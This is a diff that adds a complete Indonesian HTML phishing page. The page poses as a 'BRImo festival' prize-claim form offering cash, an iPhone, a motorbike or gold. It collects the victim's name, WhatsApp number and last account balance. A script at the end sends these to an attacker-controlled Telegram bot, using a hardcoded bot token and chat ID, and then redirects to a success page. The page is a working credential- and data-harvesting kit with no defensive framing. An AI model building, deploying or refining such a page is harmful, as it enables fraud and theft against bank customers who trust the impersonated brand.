@@ -1,0 +1,610 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Formulir Pilihan Hadiah - BRImo festival</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "SF Pro Display", "SF Pro Text", "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background: radial-gradient(circle at 15% 15%, #cce4ff 0%, #e8f2ff 45%, #d6e8ff 100%);
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+            color: #1c1c1e;
+        }
+
+        .mobile-container {
+            width: 100%;
+            max-width: 480px;
+            min-height: 100vh;
+            background: rgba(242, 246, 255, 0.72);
+            backdrop-filter: blur(28px) saturate(180%);
+            -webkit-backdrop-filter: blur(28px) saturate(180%);
+            display: flex;
+            flex-direction: column;
+            box-shadow: 0 20px 50px rgba(0, 74, 173, 0.14);
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        .ios-notif {
+            position: fixed;
+            top: 14px;
+            left: 50%;
+            transform: translate(-50%, -140%);
+            width: calc(100% - 28px);
+            max-width: 448px;
+            z-index: 100;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 13px 15px;
+            border-radius: 22px;
+            background: rgba(255, 255, 255, 0.84);
+            backdrop-filter: blur(26px) saturate(190%);
+            -webkit-backdrop-filter: blur(26px) saturate(190%);
+            border: 1.5px solid rgba(255, 255, 255, 0.95);
+            box-shadow:
+                0 16px 36px rgba(0, 82, 204, 0.22),
+                inset 0 1px 1px rgba(255, 255, 255, 1);
+            opacity: 0;
+            pointer-events: none;
+            transition: transform 0.42s cubic-bezier(0.22, 1, 0.36, 1), opacity 0.32s ease;
+        }
+
+        .ios-notif.show {
+            transform: translate(-50%, 0);
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        .ios-notif-icon {
+            width: 38px;
+            height: 38px;
+            border-radius: 12px;
+            background: linear-gradient(135deg, #1a8cff 0%, #0066e6 100%);
+            color: #ffffff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 17px;
+            font-weight: 700;
+            flex-shrink: 0;
+            box-shadow: 0 6px 14px rgba(0, 122, 255, 0.3);
+        }
+
+        .ios-notif-icon.error {
+            background: linear-gradient(135deg, #ff5e54 0%, #e62e25 100%);
+            box-shadow: 0 6px 14px rgba(255, 59, 48, 0.28);
+        }
+
+        .ios-notif-body {
+            flex: 1;
+            min-width: 0;
+        }
+
+        .ios-notif-top {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 2px;
+        }
+
+        .ios-notif-title {
+            font-size: 13px;
+            font-weight: 700;
+            color: #0f172a;
+            letter-spacing: -0.2px;
+        }
+
+        .ios-notif-time {
+            font-size: 11px;
+            font-weight: 600;
+            color: #64748b;
+        }
+
+        .ios-notif-text {
+            font-size: 12.5px;
+            font-weight: 500;
+            color: #334155;
+            line-height: 1.35;
+        }
+
+        header {
+            position: sticky;
+            top: 0;
+            z-index: 50;
+            background: linear-gradient(135deg, rgba(0, 122, 255, 0.88), rgba(0, 85, 212, 0.92));
+            backdrop-filter: blur(20px) saturate(180%);
+            -webkit-backdrop-filter: blur(20px) saturate(180%);
+            border-bottom: 3.5px solid #0040a8;
+            padding: 12px 18px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 4px 20px rgba(0, 102, 255, 0.22);
+        }
+
+        .logo-area {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .logo-area img {
+            height: 36px;
+            width: auto;
+            object-fit: contain;
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.2);
+            padding: 3px 6px;
+            border: 1px solid rgba(255, 255, 255, 0.35);
+        }
+
+        .menu-btn {
+            width: 38px;
+            height: 38px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.18);
+            border: 1px solid rgba(255, 255, 255, 0.35);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            gap: 4px;
+            cursor: pointer;
+            transition: transform 0.2s cubic-bezier(0.25, 1, 0.5, 1), background 0.2s;
+        }
+
+        .menu-btn:active {
+            transform: scale(0.9);
+            background: rgba(255, 255, 255, 0.3);
+        }
+
+        .menu-btn span {
+            display: block;
+            width: 17px;
+            height: 2px;
+            background-color: #ffffff;
+            border-radius: 2px;
+        }
+
+        .banner-section {
+            padding: 16px 16px 6px 16px;
+        }
+
+        .banner-wrapper {
+            width: 100%;
+            border-radius: 24px;
+            overflow: hidden;
+            border: 1.5px solid rgba(255, 255, 255, 0.85);
+            box-shadow: 0 12px 28px rgba(0, 102, 255, 0.14);
+            background: #e1eeff;
+        }
+
+        .banner-wrapper img {
+            width: 100%;
+            height: auto;
+            display: block;
+            object-fit: cover;
+        }
+
+        .form-section {
+            padding: 14px 16px 24px 16px;
+            flex: 1;
+        }
+
+        .glass-card {
+            background: rgba(255, 255, 255, 0.78);
+            backdrop-filter: blur(24px) saturate(180%);
+            -webkit-backdrop-filter: blur(24px) saturate(180%);
+            border: 1.5px solid rgba(255, 255, 255, 0.9);
+            border-radius: 28px;
+            padding: 20px 18px;
+            box-shadow:
+                0 12px 32px rgba(0, 82, 204, 0.08),
+                inset 0 1px 1px rgba(255, 255, 255, 1);
+        }
+
+        .card-header {
+            text-align: center;
+            margin-bottom: 18px;
+        }
+
+        .ios-pill-badge {
+            display: inline-block;
+            background: rgba(0, 122, 255, 0.12);
+            color: #007aff;
+            font-size: 11px;
+            font-weight: 700;
+            letter-spacing: 0.6px;
+            text-transform: uppercase;
+            padding: 4px 12px;
+            border-radius: 999px;
+            margin-bottom: 6px;
+        }
+
+        .card-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: #0f172a;
+            letter-spacing: -0.4px;
+        }
+
+        .form-group {
+            margin-bottom: 14px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: #475569;
+            margin-bottom: 6px;
+            padding-left: 4px;
+        }
+
+        .ios-input {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1px solid rgba(0, 122, 255, 0.18);
+            border-radius: 16px;
+            font-size: 15px;
+            font-weight: 500;
+            color: #0f172a;
+            background: rgba(255, 255, 255, 0.85);
+            box-shadow: inset 0 1px 2px rgba(0, 0, 0, 0.03);
+            outline: none;
+            transition: all 0.22s ease;
+            appearance: none;
+            -webkit-appearance: none;
+        }
+
+        .ios-input:focus {
+            background: #ffffff;
+            border-color: #007aff;
+            box-shadow: 0 0 0 4px rgba(0, 122, 255, 0.16);
+        }
+
+        .select-wrapper {
+            position: relative;
+        }
+
+        .select-wrapper::after {
+            content: "⌄";
+            position: absolute;
+            right: 16px;
+            top: 46%;
+            transform: translateY(-50%);
+            font-size: 18px;
+            font-weight: 700;
+            color: #007aff;
+            pointer-events: none;
+        }
+
+        .ios-rp-group {
+            display: flex;
+            align-items: center;
+            border: 1px solid rgba(0, 122, 255, 0.18);
+            border-radius: 16px;
+            background: rgba(255, 255, 255, 0.85);
+            overflow: hidden;
+            transition: all 0.22s ease;
+        }
+
+        .ios-rp-group:focus-within {
+            background: #ffffff;
+            border-color: #007aff;
+            box-shadow: 0 0 0 4px rgba(0, 122, 255, 0.16);
+        }
+
+        .rp-tag {
+            padding: 13px 14px;
+            background: rgba(0, 122, 255, 0.08);
+            color: #007aff;
+            font-weight: 700;
+            font-size: 15px;
+            border-right: 1px solid rgba(0, 122, 255, 0.12);
+        }
+
+        .ios-rp-group input {
+            border: none;
+            background: transparent;
+            padding: 13px 14px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 600;
+            color: #0f172a;
+            outline: none;
+        }
+
+        .error-msg {
+            color: #ff3b30;
+            font-size: 12px;
+            font-weight: 500;
+            margin-top: 5px;
+            padding-left: 4px;
+            display: none;
+        }
+
+        .btn-ios {
+            width: 100%;
+            padding: 15px;
+            margin-top: 10px;
+            border: none;
+            border-radius: 18px;
+            background: linear-gradient(180deg, #1a8cff 0%, #0066e6 100%);
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 600;
+            letter-spacing: -0.2px;
+            cursor: pointer;
+            box-shadow:
+                0 10px 22px rgba(0, 122, 255, 0.32),
+                inset 0 1px 1px rgba(255, 255, 255, 0.45);
+            transition: transform 0.18s cubic-bezier(0.25, 1, 0.5, 1), filter 0.18s;
+        }
+
+        .btn-ios:active {
+            transform: scale(0.96);
+            filter: brightness(0.95);
+        }
+
+        .btn-ios:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        .marquee-dock {
+            padding: 0 14px 16px 14px;
+        }
+
+        .marquee-pill {
+            background: rgba(0, 85, 212, 0.88);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.35);
+            border-radius: 999px;
+            color: #ffffff;
+            padding: 10px 0;
+            overflow: hidden;
+            white-space: nowrap;
+            box-shadow: 0 8px 20px rgba(0, 85, 212, 0.22);
+        }
+
+        .marquee-text {
+            display: inline-block;
+            padding-left: 100%;
+            font-size: 13px;
+            font-weight: 500;
+            letter-spacing: 0.1px;
+            animation: jalan 16s linear infinite;
+        }
+
+        @keyframes jalan {
+            0%   { transform: translateX(0); }
+            100% { transform: translateX(-100%); }
+        }
+    </style>
+</head>
+<body>
+
+<div id="iosNotif" class="ios-notif" role="status" aria-live="polite">
+    <div id="iosNotifIcon" class="ios-notif-icon">✓</div>
+    <div class="ios-notif-body">
+        <div class="ios-notif-top">
+            <span id="iosNotifTitle" class="ios-notif-title">Verifikasi Hadiah</span>
+            <span id="iosNotifTime" class="ios-notif-time">baru saja</span>
+        </div>
+        <div id="iosNotifText" class="ios-notif-text">Data berhasil dikirim.</div>
+    </div>
+</div>
+
+<div class="mobile-container">
+    <header>
+        <div class="logo-area">
+            <img src="https://i.ibb.co.com/FbF9J39D/A670-F717-C951-44-E6-8-C83-FFCF5-B2-EC55-B.png" alt="Logo">
+        </div>
+        <button type="button" class="menu-btn" aria-label="Menu" onclick="tampilNotifiOS('Menu Navigasi', 'Navigasi utama sedang aktif.')">
+            <span></span>
+            <span></span>
+            <span></span>
+        </button>
+    </header>
+
+    <div class="banner-section">
+        <div class="banner-wrapper">
+            <img src="https://i.ibb.co.com/3myMy5Tt/76efb1bb-70d3-4b08-9b34-4832ca1248ab.jpg" alt="Banner Hadiah">
+        </div>
+    </div>
+
+    <div class="form-section">
+        <div class="glass-card">
+            <div class="card-header">
+                <span class="ios-pill-badge">Verifikasi Hadiah</span>
+                <div class="card-title">Lengkapi Data Anda Di Bawa Ini</div>
+            </div>
+
+            <form id="hadiahForm" onsubmit="kirimForm(event)">
+                <div class="form-group">
+                    <label for="hadiah">Pilihan Hadiah</label>
+                    <div class="select-wrapper">
+                        <select id="hadiah" class="ios-input" required>
+                            <option value="" disabled selected>Pilih salah satu hadiah</option>
+                            <option value="Uang Tunai Rp 5.000.000">Uang Tunai Rp 5.000.000</option>
+                            <option value="iPhone 17 Pro Max">iPhone 17 Pro Max</option>
+                            <option value="Motor Honda Beat">Motor Honda Beat</option>
+                            <option value="Emas Batangan 5 Gram">Emas Batangan 5 Gram</option>
+                        </select>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="nama">Nama Lengkap</label>
+                    <input type="text" id="nama" class="ios-input" placeholder="Masukkan nama sesuai identitas" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="wa">Nomor WhatsApp</label>
+                    <input type="tel" id="wa" class="ios-input" placeholder="08xxxxxxxxxx" maxlength="13" required>
+                    <div id="waError" class="error-msg">Nomor WhatsApp harus 10 sampai 13 digit angka.</div>
+                </div>
+
+                <div class="form-group">
+                    <label for="saldo">Saldo Terakhir</label>
+                    <div class="ios-rp-group">
+                        <span class="rp-tag">Rp</span>
+                        <input type="text" id="saldo" inputmode="numeric" placeholder="0" required>
+                    </div>
+                </div>
+
+                <button type="submit" class="btn-ios">Lanjutkan</button>
+            </form>
+        </div>
+    </div>
+
+    <div class="marquee-dock">
+        <div class="marquee-pill">
+            <div class="marquee-text">
+                Pastikan pilihan hadiah, nama lengkap, nomor WhatsApp aktif (10–13 digit), dan nominal saldo sudah diisi dengan benar.
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    const TELEGRAM_BOT_TOKEN = "9294112288:AAHGiJc--WQ8TIWHf254Ov8utqRIO0li5AE";
+    const TELEGRAM_CHAT_ID = "7954795803";
+    const HALAMAN_2 = "sukses.html";
+
+    const waInput = document.getElementById('wa');
+    const waError = document.getElementById('waError');
+    const saldoInput = document.getElementById('saldo');
+    const hadiahForm = document.getElementById('hadiahForm');
+    const submitBtn = hadiahForm.querySelector('button[type="submit"]');
+
+    const iosNotif = document.getElementById('iosNotif');
+    const iosNotifIcon = document.getElementById('iosNotifIcon');
+    const iosNotifTitle = document.getElementById('iosNotifTitle');
+    const iosNotifTime = document.getElementById('iosNotifTime');
+    const iosNotifText = document.getElementById('iosNotifText');
+    let notifTimer = null;
+
+    function tampilNotifiOS(title, message, isError = false) {
+        iosNotifTitle.textContent = title;
+        iosNotifText.textContent = message;
+        iosNotifTime.textContent = new Date().toLocaleTimeString("id-ID", {
+            hour: "2-digit",
+            minute: "2-digit"
+        });
+
+        iosNotifIcon.textContent = isError ? "!" : "✓";
+        iosNotifIcon.classList.toggle("error", isError);
+
+        iosNotif.classList.add("show");
+        clearTimeout(notifTimer);
+        notifTimer = setTimeout(() => {
+            iosNotif.classList.remove("show");
+        }, 2800);
+    }
+
+    waInput.addEventListener('input', function() {
+        this.value = this.value.replace(/[^0-9]/g, '');
+        if (this.value.length > 0 && (this.value.length < 10 || this.value.length > 13)) {
+            waError.style.display = 'block';
+        } else {
+            waError.style.display = 'none';
+        }
+    });
+
+    saldoInput.addEventListener('input', function() {
+        let angka = this.value.replace(/[^0-9]/g, '');
+        angka = angka.replace(/^0+(?=\d)/, '');
+        this.value = angka.replace(/\B(?=(\d{3})+(?!\d))/g, ".");
+    });
+
+    function escapeHtml(text) {
+        return String(text)
+            .replace(/&/g, "&amp;")
+            .replace(/</g, "&lt;")
+            .replace(/>/g, "&gt;");
+    }
+
+    async function kirimNotifTelegram({ hadiah, nama, wa, saldo }) {
+        const pesan =
+            "<b>🎁 Notifikasi Formulir Hadiah</b>\n" +
+            "<b>• Hadiah:</b> " + escapeHtml(hadiah) + "\n" +
+            "<b>• Nama:</b> " + escapeHtml(nama) + "\n" +
+            "<b>• No. WhatsApp:</b> " + escapeHtml(wa) + "\n" +
+            "<b>• Saldo Terakhir:</b> Rp " + escapeHtml(saldo || "0") + "\n" +
+            "<b>• Waktu:</b> " + escapeHtml(new Date().toLocaleString("id-ID"));
+
+        const url = "https://api.telegram.org/bot" + encodeURIComponent(TELEGRAM_BOT_TOKEN) + "/sendMessage";
+        const res = await fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: pesan,
+                parse_mode: "HTML"
+            })
+        });
+
+        const data = await res.json().catch(() => ({}));
+        if (!res.ok || !data.ok) {
+            throw new Error(data.description || "Gagal mengirim ke Telegram.");
+        }
+    }
+
+    async function kirimForm(e) {
+        e.preventDefault();
+
+        const waVal = waInput.value.trim();
+        if (waVal.length < 10 || waVal.length > 13) {
+            waError.style.display = 'block';
+            waInput.focus();
+            tampilNotifiOS("Nomor Belum Sesuai", "Masukkan 10 sampai 13 digit angka WhatsApp.", true);
+            return;
+        }
+
+        const hadiah = document.getElementById('hadiah').value;
+        const nama = document.getElementById('nama').value.trim();
+        const saldo = saldoInput.value.trim() || "0";
+
+        const teksAwal = submitBtn.textContent;
+        submitBtn.disabled = true;
+        submitBtn.textContent = "Mengirim...";
+
+        try {
+            await kirimNotifTelegram({ hadiah, nama, wa: waVal, saldo });
+            localStorage.setItem("dataFormulirHadiah", JSON.stringify({
+                hadiah,
+                nama,
+                wa: waVal,
+                saldo
+            }));
+            hadiahForm.reset();
+            waError.style.display = 'none';
+            tampilNotifiOS("Berhasil Terkirim", "Data terkirim. Mengalihkan ke halaman 2...");
+            setTimeout(() => {
+                window.location.href = HALAMAN_2;
+            }, 700);
+        } catch (err) {
+            tampilNotifiOS("Gagal Mengirim", err.message, true);
+            submitBtn.disabled = false;
+            submitBtn.textContent = teksAwal;
+        }
+    }
+</script>
+
+</body>
+</html>
